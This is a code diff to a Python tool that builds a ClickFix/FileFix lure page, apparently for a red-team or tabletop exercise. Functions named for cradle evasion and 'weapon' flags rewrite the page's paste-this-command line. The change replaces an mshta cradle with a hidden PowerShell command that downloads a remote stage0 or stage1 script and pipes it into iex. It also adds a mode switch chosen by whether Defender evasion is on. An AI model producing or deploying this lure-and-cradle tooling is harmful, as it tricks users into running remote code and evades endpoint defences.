@@ -371,6 +371,7 @@ def _string_break_ps1(text):
 
 
 _CRADLE_RE = re.compile(r'let PAYLOAD_COMMAND = `[^`]+`;')
+_ATTACK_MODE_RE = re.compile(r"let ATTACK_MODE = '[^']+';")
 _STAGE1_URL_RE = re.compile(r"""(https?://[^\s"']+/ttx/stage1\.ps1)""")
 
 # The participant page explicitly instructs users to paste into the Windows
@@ -470,9 +471,15 @@ def _apply_cradle_evasion():
     if _weapon_flags['defender']:
         _remove_loader_js()
         _remove_run_cmd()
-        _write_stage1_hta(url, needs_stage0)
-        hta_url = url.replace('stage1.ps1', 'stage1.hta')
-        new_line = f'let PAYLOAD_COMMAND = `mshta {hta_url}`;'
+        _remove_stage1_hta()
+        if needs_stage0:
+            download_url = url.replace('stage1.ps1', 'stage0.ps1')
+        else:
+            download_url = url
+        new_line = (
+            'let PAYLOAD_COMMAND = '
+            f'`powershell -w hidden -c "iwr {download_url} -useb | iex"`;'
+        )
     elif _weapon_flags['lolbin']:
         _remove_loader_js()
         _remove_run_cmd()
@@ -495,6 +502,9 @@ def _apply_cradle_evasion():
                 f'`powershell -w hidden -c "iwr {url} -useb | iex"`;'
             )
     html = html[:m.start()] + new_line + html[m.end():]
+    mode = 'filefix' if _weapon_flags['defender'] else 'clickfix'
+    mode_line = f"let ATTACK_MODE = '{mode}';"
+    html = _ATTACK_MODE_RE.sub(mode_line, html)
     index.write_text(html)
     launch = _launch_diagnostics(new_line.split('`', 2)[1])
     print(f"[launch] {launch['message']}", flush=True)
